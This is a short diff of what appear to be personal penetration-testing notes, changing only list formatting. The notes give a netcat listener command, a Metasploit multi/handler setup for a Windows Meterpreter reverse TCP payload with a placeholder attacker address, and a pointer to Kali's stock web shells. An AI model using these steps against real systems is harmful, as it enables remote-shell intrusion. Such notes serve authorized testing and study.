@@ -1,13 +1,13 @@
 ## Create shell listener FIRST
 * nc -nlvp 4444
 * OR (Not allowed - WORKED) use this https://blog.rapid7.com/2009/12/28/exploiting-microsoft-iis-with-metasploit
-> $ msfconsole
-> msf> use exploit/multi/handler
-> msf (handler) > set PAYLOAD windows/meterpreter/reverse_tcp
-> msf (handler) > set LHOST 1.2.3.4
-> msf (handler) > set LPORT 8443
-> msf (handler) > set ExitOnSession false
-> msf (handler) > exploit -j
+* $ msfconsole
+* msf> use exploit/multi/handler
+* msf (handler) > set PAYLOAD windows/meterpreter/reverse_tcp
+* msf (handler) > set LHOST 1.2.3.4
+* msf (handler) > set LPORT 8443
+* msf (handler) > set ExitOnSession false
+* msf (handler) > exploit -j
 
 ## Create web payloads
 * Common webshell in Kali: /usr/share/webshells
